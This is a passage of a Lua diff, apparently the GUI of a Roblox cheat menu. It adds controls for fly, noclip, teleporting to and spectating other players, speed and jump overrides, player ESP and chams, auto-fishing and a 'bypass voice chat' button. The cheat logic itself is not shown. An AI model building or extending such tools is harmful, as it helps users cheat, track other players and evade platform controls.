+	local function addSliderInputRow(card, tabName, order, labelText, minVal, maxVal, getVal, setVal, formatSuffix, onResetIndividual, toggleOpts)
+		local row = Instance.new("Frame")
+		row.LayoutOrder = order
+		row.Size = UDim2.new(1, 0, 0, 31)
+		row.BackgroundTransparency = 1
+		row.Parent = card
+
+		local hasResetBtn = (type(onResetIndividual) == "function")
+		local hasToggle = (type(toggleOpts) == "table")
+
+		local rightOffset = 0
+		if hasToggle then
+			local track = Instance.new("TextButton")
+			track.Size = UDim2.new(0, 34, 0, 18)
+			track.AnchorPoint = Vector2.new(1, 0)
+			track.Position = UDim2.new(1, 0, 0, -1)
+			track.BackgroundColor3 = THEME.SwitchOff
+			track.Text = ""
+			track.AutoButtonColor = false
+			track.Parent = row
+			addCorner(track, 9)
+
+			local knob = Instance.new("Frame")
+			knob.Size = UDim2.new(0, 12, 0, 12)
+			knob.AnchorPoint = Vector2.new(0, 0.5)
+			knob.Position = UDim2.new(0, 3, 0.5, 0)
+			knob.BackgroundColor3 = THEME.Knob
+			knob.BorderSizePixel = 0
+			knob.Parent = track
+			addCorner(knob, 6)
+
+			track.MouseButton1Click:Connect(toggleOpts.OnToggle)
+			UIRefs.Switches[toggleOpts.SwitchKey] = {
+				Track = track,
+				Knob = knob,
+			}
+			rightOffset += 38
+
+			if toggleOpts.ActionName then
+				local keyPill = Instance.new("TextButton")
+				keyPill.Size = UDim2.new(0, 42, 0, 18)
+				keyPill.AnchorPoint = Vector2.new(1, 0)
+				keyPill.Position = UDim2.new(1, -rightOffset, 0, -1)
+				keyPill.BackgroundColor3 = THEME.PillBg
+				keyPill.TextColor3 = THEME.TextSub
+				keyPill.Font = Enum.Font.GothamMedium
+				keyPill.TextSize = 9
+				keyPill.Text = keyName(Config.Keybinds[toggleOpts.ActionName])
+				keyPill.Parent = row
+				addCorner(keyPill, 9)
+				addStroke(keyPill, THEME.Stroke, 1)
+
+				keyPill.MouseButton1Click:Connect(function()
+					startKeybindCapture(toggleOpts.ActionName)
+				end)
+
+				UIRefs.KeyBtns[toggleOpts.ActionName] = keyPill
+				rightOffset += 46
+			end
+		end
+
+		local resetBtnRef = nil
+		if hasResetBtn then
+			local singleResetBtn = Instance.new("TextButton")
+			singleResetBtn.Size = UDim2.new(0, 17, 0, 17)
+			singleResetBtn.AnchorPoint = Vector2.new(1, 0)
+			singleResetBtn.Position = UDim2.new(1, -rightOffset, 0, 0)
+			singleResetBtn.BackgroundColor3 = THEME.PillBg
+			singleResetBtn.TextColor3 = THEME.TextSub
+			singleResetBtn.Font = Enum.Font.GothamBold
+			singleResetBtn.TextSize = 11
+			singleResetBtn.Text = "↺"
+			singleResetBtn.Parent = row
+			addCorner(singleResetBtn, 5)
+			addStroke(singleResetBtn, THEME.Stroke, 1)
+			resetBtnRef = singleResetBtn
+			rightOffset += 20
+		end
+
+		local suffix = formatSuffix or ""
+		local valBox = Instance.new("TextBox")
+		valBox.Size = UDim2.new(0, 32, 0, 16)
+		valBox.AnchorPoint = Vector2.new(1, 0)
+		valBox.Position = UDim2.new(1, -rightOffset, 0, 0)
+		valBox.BackgroundTransparency = 1
+		valBox.Text = tostring(getVal()) .. suffix
+		valBox.TextColor3 = THEME.TextMain
+		valBox.Font = Enum.Font.GothamBold
+		valBox.TextSize = 11
+		valBox.TextXAlignment = Enum.TextXAlignment.Right
+		valBox.ClearTextOnFocus = true
+		valBox.Parent = row
+		rightOffset += 34
+
+		local lbl = Instance.new("TextLabel")
+		lbl.Size = UDim2.new(1, -rightOffset, 0, 16)
+		lbl.BackgroundTransparency = 1
+		lbl.Text = labelText
+		lbl.TextColor3 = THEME.TextMain
+		lbl.Font = Enum.Font.GothamMedium
+		lbl.TextSize = 11
+		lbl.TextTruncate = Enum.TextTruncate.AtEnd
+		lbl.TextXAlignment = Enum.TextXAlignment.Left
+		lbl.Parent = row
+
+		local barBtn = Instance.new("TextButton")
+		barBtn.Size = UDim2.new(1, 0, 0, 6)
+		barBtn.Position = UDim2.new(0, 0, 0, 21)
+		barBtn.BackgroundColor3 = THEME.PillBg
+		barBtn.BorderSizePixel = 0
+		barBtn.Text = ""
+		barBtn.AutoButtonColor = false
+		barBtn.Parent = row
+		addCorner(barBtn, 3)
+
+		local barFill = Instance.new("Frame")
+		local ratio = math.clamp((getVal() - minVal) / (maxVal - minVal), 0.03, 1)
+		barFill.Size = UDim2.new(ratio, 0, 1, 0)
+		barFill.BackgroundColor3 = THEME.AccentBar
+		barFill.BorderSizePixel = 0
+		barFill.Parent = barBtn
+		addCorner(barFill, 3)
+
+		local function syncBar()
+			local r = math.clamp((getVal() - minVal) / (maxVal - minVal), 0.03, 1)
+			barFill.Size = UDim2.new(r, 0, 1, 0)
+			valBox.Text = tostring(getVal()) .. suffix
+		end
+
+		if resetBtnRef then
+			resetBtnRef.MouseButton1Click:Connect(function()
+				onResetIndividual()
+				syncBar()
+				resetBtnRef.TextColor3 = THEME.AccentBar
+				task.delay(0.35, function()
+					if resetBtnRef then
+						resetBtnRef.TextColor3 = THEME.TextSub
+					end
+				end)
+			end)
+		end
+
+		local sliding = false
+		local function updateFromX(posX)
+			local absX = barBtn.AbsolutePosition.X
+			local absW = barBtn.AbsoluteSize.X
+			if absW <= 0 then return end
+			local alpha = math.clamp((posX - absX) / absW, 0, 1)
+			local rawVal = minVal + (maxVal - minVal) * alpha
+			setVal(math.floor(rawVal + 0.5))
+			syncBar()
+		end
+
+		barBtn.InputBegan:Connect(function(input)
+			if input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch then
+				sliding = true
+				updateFromX(input.Position.X)
+			end
+		end)
+
+		UserInputService.InputChanged:Connect(function(input)
+			if sliding and (input.UserInputType == Enum.UserInputType.MouseMovement or input.UserInputType == Enum.UserInputType.Touch) then
+				updateFromX(input.Position.X)
+			end
+		end)
+
+		UserInputService.InputEnded:Connect(function(input)
+			if sliding and (input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch) then
+				sliding = false
+			end
+		end)
+
+		valBox.FocusLost:Connect(function()
+			local cleanText = string.gsub(valBox.Text, "%%", "")
+			local num = tonumber(cleanText)
+			if num then
+				setVal(math.clamp(num, minVal, maxVal))
+			end
+			syncBar()
+		end)
+
+		registerSearch(tabName, row, labelText)
+		return valBox, syncBar
+	end
+
+	-- ==========================================
+	-- HALAMAN 1: MOVEMENT
+	-- ==========================================
+	local movLeft, movRight = createTwoColumnPage("Movement")
+
+	local cardMobility = createCard(movLeft, 1, "Mobility")
+	addToggleSwitchRow(cardMobility, "Movement", 1, "Freecam", "Freecam", "Freecam", function()
+		setFreecam(not Config.Freecam.Enabled)
+	end)
+	addToggleSwitchRow(cardMobility, "Movement", 2, "Fly (Auto NoClip)", "Fly", "Fly", function()
+		setFly(not Config.Fly.Enabled)
+	end)
+	addToggleSwitchRow(cardMobility, "Movement", 3, "NoClip", "NoClip", "NoClip", function()
+		setNoClip(not Config.NoClip.Enabled)
+	end)
+
+	local resetCharBtn = Instance.new("TextButton")
+	resetCharBtn.LayoutOrder = 4
+	resetCharBtn.Size = UDim2.new(1, 0, 0, 26)
+	resetCharBtn.BackgroundColor3 = THEME.BtnAction
+	resetCharBtn.TextColor3 = THEME.TextMain
+	resetCharBtn.Font = Enum.Font.GothamBold
+	resetCharBtn.TextSize = 11
+	resetCharBtn.Text = "Reset All to Default"
+	resetCharBtn.Parent = cardMobility
+	addCorner(resetCharBtn, 8)
+	addStroke(resetCharBtn, THEME.Stroke, 1)
+
+	resetCharBtn.MouseButton1Click:Connect(function()
+		resetCharacterAndStats()
+		resetCharBtn.Text = "All Reset to Default!"
+		task.delay(1.2, function()
+			if resetCharBtn then
+				resetCharBtn.Text = "Reset All to Default"
+			end
+		end)
+	end)
+	registerSearch("Movement", resetCharBtn, "Reset All Character Speed Default")
+
+	-- Kartu Kiri Bawah: Player Actions (Tombol Besar + Search Display Name / Username)
+	local cardPlayers = createCard(movLeft, 2, "Player Actions")
+
+	local tpMenuBtn = Instance.new("TextButton")
+	tpMenuBtn.LayoutOrder = 1
+	tpMenuBtn.Size = UDim2.new(1, 0, 0, 36)
+	tpMenuBtn.BackgroundColor3 = THEME.BtnAction
+	tpMenuBtn.TextColor3 = THEME.TextMain
+	tpMenuBtn.Font = Enum.Font.GothamBold
+	tpMenuBtn.TextSize = 13
+	tpMenuBtn.Text = "Teleport Player"
+	tpMenuBtn.Parent = cardPlayers
+	addCorner(tpMenuBtn, 9)
+	addStroke(tpMenuBtn, THEME.Stroke, 1)
+
+	local specMenuBtn = Instance.new("TextButton")
+	specMenuBtn.LayoutOrder = 2
+	specMenuBtn.Size = UDim2.new(1, 0, 0, 36)
+	specMenuBtn.BackgroundColor3 = THEME.BtnAction
+	specMenuBtn.TextColor3 = THEME.TextMain
+	specMenuBtn.Font = Enum.Font.GothamBold
+	specMenuBtn.TextSize = 13
+	specMenuBtn.Text = "Spectate Player"
+	specMenuBtn.Parent = cardPlayers
+	addCorner(specMenuBtn, 9)
+	addStroke(specMenuBtn, THEME.Stroke, 1)
+
+	local stopSpecBtn = Instance.new("TextButton")
+	stopSpecBtn.LayoutOrder = 3
+	stopSpecBtn.Size = UDim2.new(1, 0, 0, 34)
+	stopSpecBtn.BackgroundColor3 = Color3.fromRGB(165, 55, 65)
+	stopSpecBtn.TextColor3 = Color3.new(1, 1, 1)
+	stopSpecBtn.Font = Enum.Font.GothamBold
+	stopSpecBtn.TextSize = 12
+	stopSpecBtn.Text = "Stop Spectate"
+	stopSpecBtn.Visible = false
+	stopSpecBtn.Parent = cardPlayers
+	addCorner(stopSpecBtn, 9)
+	UIRefs.StopSpectateBtn = stopSpecBtn
+
+	stopSpecBtn.MouseButton1Click:Connect(function()
+		stopSpectate()
+	end)
+
+	-- Panel Daftar Display Player dengan Search Input
+	local playerPickerPanel = Instance.new("Frame")
+	playerPickerPanel.LayoutOrder = 4
+	playerPickerPanel.Size = UDim2.new(1, 0, 0, 195)
+	playerPickerPanel.BackgroundColor3 = THEME.DropdownBg
+	playerPickerPanel.BorderSizePixel = 0
+	playerPickerPanel.Visible = false
+	playerPickerPanel.Parent = cardPlayers
+	addCorner(playerPickerPanel, 9)
+	addStroke(playerPickerPanel, THEME.Stroke, 1)
+	registerTransparent(playerPickerPanel, 0.85)
+	UIRefs.PlayerPickerPanel = playerPickerPanel
+
+	local pickerHeader = Instance.new("TextLabel")
+	pickerHeader.Size = UDim2.new(1, -14, 0, 18)
+	pickerHeader.Position = UDim2.new(0, 8, 0, 6)
+	pickerHeader.BackgroundTransparency = 1
+	pickerHeader.Text = "Tap Display Player to Teleport:"
+	pickerHeader.TextColor3 = THEME.AccentBar
+	pickerHeader.Font = Enum.Font.GothamBold
+	pickerHeader.TextSize = 11
+	pickerHeader.TextXAlignment = Enum.TextXAlignment.Left
+	pickerHeader.Parent = playerPickerPanel
+
+	local playerSearchBox = Instance.new("TextBox")
+	playerSearchBox.Size = UDim2.new(1, -12, 0, 30)
+	playerSearchBox.Position = UDim2.new(0, 6, 0, 26)
+	playerSearchBox.BackgroundColor3 = THEME.PillBg
+	playerSearchBox.PlaceholderText = "Search display name or username..."
+	playerSearchBox.PlaceholderColor3 = THEME.TextSection
+	playerSearchBox.Text = ""
+	playerSearchBox.TextColor3 = THEME.TextMain
+	playerSearchBox.Font = Enum.Font.Gotham
+	playerSearchBox.TextSize = 11
+	playerSearchBox.ClearTextOnFocus = false
+	playerSearchBox.Parent = playerPickerPanel
+	addCorner(playerSearchBox, 7)
+	addStroke(playerSearchBox, THEME.Stroke, 1)
+
+	local pickerScroll = Instance.new("ScrollingFrame")
+	pickerScroll.Size = UDim2.new(1, -10, 1, -64)
+	pickerScroll.Position = UDim2.new(0, 5, 0, 60)
+	pickerScroll.BackgroundTransparency = 1
+	pickerScroll.BorderSizePixel = 0
+	pickerScroll.ScrollBarThickness = 3
+	pickerScroll.ScrollBarImageColor3 = THEME.AccentBar
+	pickerScroll.AutomaticCanvasSize = Enum.AutomaticSize.Y
+	pickerScroll.CanvasSize = UDim2.new(0, 0, 0, 0)
+	pickerScroll.Parent = playerPickerPanel
+
+	local pickerList = Instance.new("UIListLayout")
+	pickerList.FillDirection = Enum.FillDirection.Vertical
+	pickerList.SortOrder = Enum.SortOrder.LayoutOrder
+	pickerList.Padding = UDim.new(0, 4)
+	pickerList.Parent = pickerScroll
+
+	refreshPlayerPickerList = function()
+		for _, child in ipairs(pickerScroll:GetChildren()) do
+			if child:IsA("GuiObject") then
+				child:Destroy()
+			end
+		end
+
+		pickerHeader.Text = (playerPickerMode == "Teleport")
+			and "Tap Player to Teleport:"
+			or "Tap Player to Spectate:"
+
+		local q = string.lower((playerSearchBox.Text or ""):gsub("^%s+", ""):gsub("%s+$", ""))
+		local count = 0
+
+		for _, plr in ipairs(Players:GetPlayers()) do
+			if plr ~= player then
+				local dispLower = string.lower(plr.DisplayName)
+				local userLower = string.lower(plr.Name)
+				local matched = (q == "")
+					or (string.find(dispLower, q, 1, true) ~= nil)
+					or (string.find(userLower, q, 1, true) ~= nil)
+
+				if matched then
+					count += 1
+					local pRow = Instance.new("TextButton")
+					pRow.LayoutOrder = count
+					pRow.Size = UDim2.new(1, -4, 0, 36)
+					pRow.BackgroundColor3 = THEME.PillBg
+					pRow.Text = ""
+					pRow.Parent = pickerScroll
+					addCorner(pRow, 8)
+					addStroke(pRow, THEME.Stroke, 1)
+
+					local dispLbl = Instance.new("TextLabel")
+					dispLbl.Size = UDim2.new(1, -16, 0, 17)
+					dispLbl.Position = UDim2.new(0, 9, 0, 3)
+					dispLbl.BackgroundTransparency = 1
+					dispLbl.Text = plr.DisplayName
+					dispLbl.TextColor3 = THEME.TextMain
+					dispLbl.Font = Enum.Font.GothamBold
+					dispLbl.TextSize = 12
+					dispLbl.TextTruncate = Enum.TextTruncate.AtEnd
+					dispLbl.TextXAlignment = Enum.TextXAlignment.Left
+					dispLbl.Parent = pRow
+
+					local usrLbl = Instance.new("TextLabel")
+					usrLbl.Size = UDim2.new(1, -16, 0, 13)
+					usrLbl.Position = UDim2.new(0, 9, 0, 19)
+					usrLbl.BackgroundTransparency = 1
+					usrLbl.Text = "@" .. plr.Name
+					usrLbl.TextColor3 = THEME.TextSub
+					usrLbl.Font = Enum.Font.Gotham
+					usrLbl.TextSize = 10
+					usrLbl.TextTruncate = Enum.TextTruncate.AtEnd
+					usrLbl.TextXAlignment = Enum.TextXAlignment.Left
+					usrLbl.Parent = pRow
+
+					pRow.MouseButton1Click:Connect(function()
+						if playerPickerMode == "Teleport" then
+							teleportToPlayer(plr)
+						else
+							spectatePlayer(plr)
+						end
+						isPlayerPickerOpen = false
+						playerPickerPanel.Visible = false
+					end)
+				end
+			end
+		end
+
+		if count == 0 then
+			local noPlrLbl = Instance.new("TextLabel")
+			noPlrLbl.Size = UDim2.new(1, 0, 0, 32)
+			noPlrLbl.BackgroundTransparency = 1
+			noPlrLbl.Text = (q == "") and "No other players in server" or "No matching player found"
+			noPlrLbl.TextColor3 = THEME.TextSub
+			noPlrLbl.Font = Enum.Font.Gotham
+			noPlrLbl.TextSize = 11
+			noPlrLbl.Parent = pickerScroll
+		end
+	end
+
+	playerSearchBox:GetPropertyChangedSignal("Text"):Connect(function()
+		refreshPlayerPickerList()
+	end)
+
+	local function openPlayerPicker(mode)
+		if isPlayerPickerOpen and playerPickerMode == mode then
+			isPlayerPickerOpen = false
+			playerPickerPanel.Visible = false
+			return
+		end
+		playerPickerMode = mode
+		playerSearchBox.Text = ""
+		isPlayerPickerOpen = true
+		refreshPlayerPickerList()
+		playerPickerPanel.Visible = true
+	end
+
+	tpMenuBtn.MouseButton1Click:Connect(function()
+		openPlayerPicker("Teleport")
+	end)
+
+	specMenuBtn.MouseButton1Click:Connect(function()
+		openPlayerPicker("Spectate")
+	end)
+
+	registerSearch("Movement", tpMenuBtn, "Teleport Player")
+	registerSearch("Movement", specMenuBtn, "Spectate Player")
+
+	-- Kartu Kanan: Speed & Teleport
+	local cardTuning = createCard(movRight, 1, "Speed & Teleport")
+
+	UIRefs.FreecamSpeedVal, UIRefs.FreecamSpeedSync = addSliderInputRow(
+		cardTuning,
+		"Movement",
+		1,
+		"Freecam Speed",
+		5,
+		250,
+		function() return Config.Freecam.Speed end,
+		function(v) Config.Freecam.Speed = v end,
+		"",
+		function() Config.Freecam.Speed = DEFAULT_FREECAM_SPEED end,
+		nil
+	)
+
+	UIRefs.FlySpeedVal, UIRefs.FlySpeedSync = addSliderInputRow(
+		cardTuning,
+		"Movement",
+		2,
+		"Fly Speed",
+		10,
+		300,
+		function() return Config.Fly.Speed end,
+		function(v) Config.Fly.Speed = v end,
+		"",
+		function() Config.Fly.Speed = DEFAULT_FLY_SPEED end,
+		nil
+	)
+
+	UIRefs.WalkSpeedVal, UIRefs.WalkSpeedSync = addSliderInputRow(
+		cardTuning,
+		"Movement",
+		3,
+		"Walk Speed",
+		1,
+		250,
+		function() return Config.Movement.WalkSpeed end,
+		function(v) applyWalkSpeedToChar(v) end,
+		"",
+		function() applyWalkSpeedToChar(DEFAULT_WALK_SPEED) end,
+		{
+			SwitchKey = "WalkSpeed",
+			ActionName = "WalkSpeed",
+			OnToggle = function()
+				setWalkSpeedEnabled(not Config.Movement.WalkSpeedEnabled)
+			end,
+		}
+	)
+
+	UIRefs.JumpPowerVal, UIRefs.JumpPowerSync = addSliderInputRow(
+		cardTuning,
+		"Movement",
+		4,
+		"JumpPower",
+		10,
+		350,
+		function() return Config.Movement.JumpPower end,
+		function(v) applyJumpPowerToChar(v) end,
+		"",
+		function() applyJumpPowerToChar(DEFAULT_JUMP_POWER) end,
+		{
+			SwitchKey = "JumpPower",
+			ActionName = "JumpPower",
+			OnToggle = function()
+				setJumpPowerEnabled(not Config.Movement.JumpPowerEnabled)
+			end,
+		}
+	)
+
+	UIRefs.ClickTPStatus = addKeybindOnlyRow(cardTuning, "Movement", 5, "ClickTP (Hold + Click)", "ClickTP")
+
+	-- ==========================================
+	-- HALAMAN 2: VISUALS
+	-- ==========================================
+	local visLeft, visRight = createTwoColumnPage("Visuals")
+
+	local cardEspMain = createCard(visLeft, 1, "Player ESP")
+	addToggleSwitchRow(cardEspMain, "Visuals", 1, "Enable ESP", "ESP", "ESP", function()
+		setESP(not Config.ESP.Enabled)
+	end)
+	addToggleSwitchRow(cardEspMain, "Visuals", 2, "Chams Highlight", "Chams", nil, function()
+		Config.ESP.Chams = not Config.ESP.Chams
+		refreshAllESP()
+		refreshGUIState()
+	end)
+
+	local cardEspInfo = createCard(visRight, 1, "Nameplates & Color")
+	addToggleSwitchRow(cardEspInfo, "Visuals", 1, "Display Name", "DisplayName", nil, function()
+		Config.ESP.ShowDisplayName = not Config.ESP.ShowDisplayName
+		refreshAllESP()
+		refreshGUIState()
+	end)
+	addToggleSwitchRow(cardEspInfo, "Visuals", 2, "Username (@)", "Username", nil, function()
+		Config.ESP.ShowUsername = not Config.ESP.ShowUsername
+		refreshAllESP()
+		refreshGUIState()
+	end)
+
+	local colorRow = Instance.new("Frame")
+	colorRow.LayoutOrder = 3
+	colorRow.Size = UDim2.new(1, 0, 0, 26)
+	colorRow.BackgroundTransparency = 1
+	colorRow.Parent = cardEspInfo
+
+	local colorTitle = Instance.new("TextLabel")
+	colorTitle.Size = UDim2.new(0.42, 0, 1, 0)
+	colorTitle.BackgroundTransparency = 1
+	colorTitle.Text = "Chams Color"
+	colorTitle.TextColor3 = THEME.TextMain
+	colorTitle.Font = Enum.Font.GothamMedium
+	colorTitle.TextSize = 12
+	colorTitle.TextXAlignment = Enum.TextXAlignment.Left
+	colorTitle.Parent = colorRow
+
+	local colorPillBtn = Instance.new("TextButton")
+	colorPillBtn.Size = UDim2.new(0.58, 0, 0, 24)
+	colorPillBtn.Position = UDim2.new(0.42, 0, 0.5, -12)
+	colorPillBtn.BackgroundColor3 = THEME.PillBg
+	colorPillBtn.Text = ""
+	colorPillBtn.Parent = colorRow
+	addCorner(colorPillBtn, 12)
+	addStroke(colorPillBtn, THEME.Stroke, 1)
+
+	local colorSwatch = Instance.new("Frame")
+	colorSwatch.Size = UDim2.new(0, 12, 0, 12)
+	colorSwatch.Position = UDim2.new(0, 8, 0.5, -6)
+	colorSwatch.BackgroundColor3 = palette[1].color
+	colorSwatch.BorderSizePixel = 0
+	colorSwatch.Parent = colorPillBtn
+	addCorner(colorSwatch, 6)
+	UIRefs.ColorSwatch = colorSwatch
+
+	local colorLabel = Instance.new("TextLabel")
+	colorLabel.Size = UDim2.new(1, -38, 1, 0)
+	colorLabel.Position = UDim2.new(0, 25, 0, 0)
+	colorLabel.BackgroundTransparency = 1
+	colorLabel.Text = palette[1].name
+	colorLabel.TextColor3 = THEME.TextMain
+	colorLabel.Font = Enum.Font.GothamMedium
+	colorLabel.TextSize = 10
+	colorLabel.TextTruncate = Enum.TextTruncate.AtEnd
+	colorLabel.TextXAlignment = Enum.TextXAlignment.Left
+	colorLabel.Parent = colorPillBtn
+	UIRefs.ColorLabel = colorLabel
+
+	local colorArrow = Instance.new("TextLabel")
+	colorArrow.Size = UDim2.new(0, 14, 1, 0)
+	colorArrow.Position = UDim2.new(1, -16, 0, 0)
+	colorArrow.BackgroundTransparency = 1
+	colorArrow.Text = "v"
+	colorArrow.TextColor3 = THEME.TextSub
+	colorArrow.Font = Enum.Font.GothamBold
+	colorArrow.TextSize = 10
+	colorArrow.Parent = colorPillBtn
+	UIRefs.ColorArrow = colorArrow
+
+	local dropdownScroll = Instance.new("ScrollingFrame")
+	dropdownScroll.LayoutOrder = 4
+	dropdownScroll.Size = UDim2.new(1, 0, 0, 152)
+	dropdownScroll.BackgroundColor3 = THEME.DropdownBg
+	dropdownScroll.BorderSizePixel = 0
+	dropdownScroll.ScrollBarThickness = 3
+	dropdownScroll.ScrollBarImageColor3 = THEME.AccentBar
+	dropdownScroll.AutomaticCanvasSize = Enum.AutomaticSize.Y
+	dropdownScroll.CanvasSize = UDim2.new(0, 0, 0, 0)
+	dropdownScroll.Visible = false
+	dropdownScroll.Parent = cardEspInfo
+	addCorner(dropdownScroll, 8)
+	addStroke(dropdownScroll, THEME.Stroke, 1)
+	registerTransparent(dropdownScroll, 0.85)
+	UIRefs.ColorDropdownList = dropdownScroll
+
+	local dropPad = Instance.new("UIPadding")
+	dropPad.PaddingTop = UDim.new(0, 4)
+	dropPad.PaddingBottom = UDim.new(0, 4)
+	dropPad.PaddingLeft = UDim.new(0, 4)
+	dropPad.PaddingRight = UDim.new(0, 6)
+	dropPad.Parent = dropdownScroll
+
+	local dropList = Instance.new("UIListLayout")
+	dropList.FillDirection = Enum.FillDirection.Vertical
+	dropList.SortOrder = Enum.SortOrder.LayoutOrder
+	dropList.Padding = UDim.new(0, 3)
+	dropList.Parent = dropdownScroll
+
+	for idx, entry in ipairs(palette) do
+		local optBtn = Instance.new("TextButton")
+		optBtn.LayoutOrder = idx
+		optBtn.Size = UDim2.new(1, 0, 0, 23)
+		optBtn.BackgroundColor3 = THEME.DropdownBg
+		optBtn.Text = ""
+		optBtn.Parent = dropdownScroll
+		addCorner(optBtn, 6)
+
+		local swatch = Instance.new("Frame")
+		swatch.Size = UDim2.new(0, 12, 0, 12)
+		swatch.Position = UDim2.new(0, 7, 0.5, -6)
+		swatch.BackgroundColor3 = entry.color
+		swatch.BorderSizePixel = 0
+		swatch.Parent = optBtn
+		addCorner(swatch, 6)
+		addStroke(swatch, THEME.Stroke, 1)
+
+		local nameLbl = Instance.new("TextLabel")
+		nameLbl.Size = UDim2.new(1, -44, 1, 0)
+		nameLbl.Position = UDim2.new(0, 25, 0, 0)
+		nameLbl.BackgroundTransparency = 1
+		nameLbl.Text = entry.name
+		nameLbl.TextColor3 = THEME.TextSub
+		nameLbl.Font = Enum.Font.GothamMedium
+		nameLbl.TextSize = 11
+		nameLbl.TextXAlignment = Enum.TextXAlignment.Left
+		nameLbl.Parent = optBtn
+
+		local checkLbl = Instance.new("TextLabel")
+		checkLbl.Size = UDim2.new(0, 18, 1, 0)
+		checkLbl.Position = UDim2.new(1, -20, 0, 0)
+		checkLbl.BackgroundTransparency = 1
+		checkLbl.Text = "✓"
+		checkLbl.TextColor3 = THEME.AccentBar
+		checkLbl.Font = Enum.Font.GothamBold
+		checkLbl.TextSize = 11
+		checkLbl.Visible = (idx == Config.ESP.ColorIndex)
+		checkLbl.Parent = optBtn
+
+		optBtn.MouseButton1Click:Connect(function()
+			Config.ESP.ColorIndex = idx
+			Config.ESP.ChamsColor = entry.color
+			setColorDropdownOpen(false)
+			refreshAllESP()
+			refreshGUIState()
+		end)
+
+		UIRefs.ColorOptionRows[idx] = {
+			Row = optBtn,
+			NameLabel = nameLbl,
+			CheckLabel = checkLbl,
+		}
+	end
+
+	colorPillBtn.MouseButton1Click:Connect(function()
+		setColorDropdownOpen(not isColorDropdownOpen)
+	end)
+	registerSearch("Visuals", colorRow, "Chams Color")
+
+	-- ==========================================
+	-- HALAMAN 3: UTILITY
+	-- ==========================================
+	local utlLeft, utlRight = createTwoColumnPage("Utility")
+
+	local cardSystem = createCard(utlLeft, 1, "Menu & Server")
+
+	addToggleSwitchRow(cardSystem, "Utility", 1, "Hide GUIs v1 (All)", "HideGUIsV1", "HideGUIsV1", function()
+		if Config.HideGUIs.Mode == "V1" then
+			setHideGUIsMode("None")
+		else
+			setHideGUIsMode("V1")
+		end
+	end)
+
+	addToggleSwitchRow(cardSystem, "Utility", 2, "Hide GUIs v2 (Server)", "HideGUIsV2", "HideGUIsV2", function()
+		if Config.HideGUIs.Mode == "V2" then
+			setHideGUIsMode("None")
+		else
+			setHideGUIsMode("V2")
+		end
+	end)
+
+	addKeybindOnlyRow(cardSystem, "Utility", 3, "Command Bar", "CommandBar")
+
+	if not IS_MOBILE then
+		addKeybindOnlyRow(cardSystem, "Utility", 4, "Hide Menu (PC)", "HideGUI")
+	end
+
+	local _, syncTransBar = addSliderInputRow(
+		cardSystem,
+		"Utility",
+		5,
+		"Menu Transparency",
+		0,
+		85,
+		function()
+			return math.floor(Config.Menu.Transparency * 100 + 0.5)
+		end,
+		function(pct)
+			applyMenuTransparency(pct / 100)
+		end,
+		"%",
+		nil,
+		nil
+	)
+	UIRefs.TransparencySync = syncTransBar
+
+	local rejoinRow = Instance.new("Frame")
+	rejoinRow.LayoutOrder = 6
+	rejoinRow.Size = UDim2.new(1, 0, 0, 26)
+	rejoinRow.BackgroundTransparency = 1
+	rejoinRow.Parent = cardSystem
+
+	local rejoinBtn = Instance.new("TextButton")
+	rejoinBtn.Size = UDim2.new(1, -62, 1, 0)
+	rejoinBtn.BackgroundColor3 = THEME.BtnAction
+	rejoinBtn.TextColor3 = THEME.TextMain
+	rejoinBtn.Font = Enum.Font.GothamBold
+	rejoinBtn.TextSize = 11
+	rejoinBtn.Text = "Rejoin Server"
+	rejoinBtn.Parent = rejoinRow
+	addCorner(rejoinBtn, 8)
+	addStroke(rejoinBtn, THEME.Stroke, 1)
+	UIRefs.RejoinBtn = rejoinBtn
+
+	rejoinBtn.MouseButton1Click:Connect(function()
+		triggerRejoin()
+	end)
+
+	local rejoinKeyPill = Instance.new("TextButton")
+	rejoinKeyPill.Size = UDim2.new(0, 56, 0, 22)
+	rejoinKeyPill.AnchorPoint = Vector2.new(1, 0.5)
+	rejoinKeyPill.Position = UDim2.new(1, 0, 0.5, 0)
+	rejoinKeyPill.BackgroundColor3 = THEME.PillBg
+	rejoinKeyPill.TextColor3 = THEME.TextSub
+	rejoinKeyPill.Font = Enum.Font.GothamMedium
+	rejoinKeyPill.TextSize = 10
+	rejoinKeyPill.Text = keyName(Config.Keybinds.Rejoin)
+	rejoinKeyPill.Parent = rejoinRow
+	addCorner(rejoinKeyPill, 11)
+	addStroke(rejoinKeyPill, THEME.Stroke, 1)
+	UIRefs.KeyBtns["Rejoin"] = rejoinKeyPill
+
+	rejoinKeyPill.MouseButton1Click:Connect(function()
+		startKeybindCapture("Rejoin")
+	end)
+	registerSearch("Utility", rejoinRow, "Rejoin Server")
+
+	local cardScripts = createCard(utlRight, 1, "Script:")
+
+	local autoFishBtn = Instance.new("TextButton")
+	autoFishBtn.LayoutOrder = 1
+	autoFishBtn.Size = UDim2.new(1, 0, 0, 28)
+	autoFishBtn.BackgroundColor3 = THEME.BtnAction
+	autoFishBtn.TextColor3 = THEME.TextMain
+	autoFishBtn.Font = Enum.Font.GothamBold
+	autoFishBtn.TextSize = 11
+	autoFishBtn.Text = "AUTO FISH IDH"
+	autoFishBtn.Parent = cardScripts
+	addCorner(autoFishBtn, 8)
+	addStroke(autoFishBtn, THEME.Stroke, 1)
+	UIRefs.AutoFishBtn = autoFishBtn
+
+	autoFishBtn.MouseButton1Click:Connect(function()
+		runAutoFishScript()
+	end)
+	registerSearch("Utility", autoFishBtn, "AUTO FISH IDH")
+
+	local bypassVcBtn = Instance.new("TextButton")
+	bypassVcBtn.LayoutOrder = 2
+	bypassVcBtn.Size = UDim2.new(1, 0, 0, 28)
+	bypassVcBtn.BackgroundColor3 = THEME.BtnAction
+	bypassVcBtn.TextColor3 = THEME.TextMain
+	bypassVcBtn.Font = Enum.Font.GothamBold
+	bypassVcBtn.TextSize = 11
+	bypassVcBtn.Text = "BYPASS VOICE CHAT"
+	bypassVcBtn.Parent = cardScripts
+	addCorner(bypassVcBtn, 8)
+	addStroke(bypassVcBtn, THEME.Stroke, 1)
+	UIRefs.BypassVCBtn = bypassVcBtn
+
+	bypassVcBtn.MouseButton1Click:Connect(function()
+		runBypassVCScript()
+	end)
+	registerSearch("Utility", bypassVcBtn, "BYPASS VOICE CHAT")
+
+	local vcNote = Instance.new("TextLabel")
+	vcNote.LayoutOrder = 3
+	vcNote.Size = UDim2.new(1, 0, 0, 24)
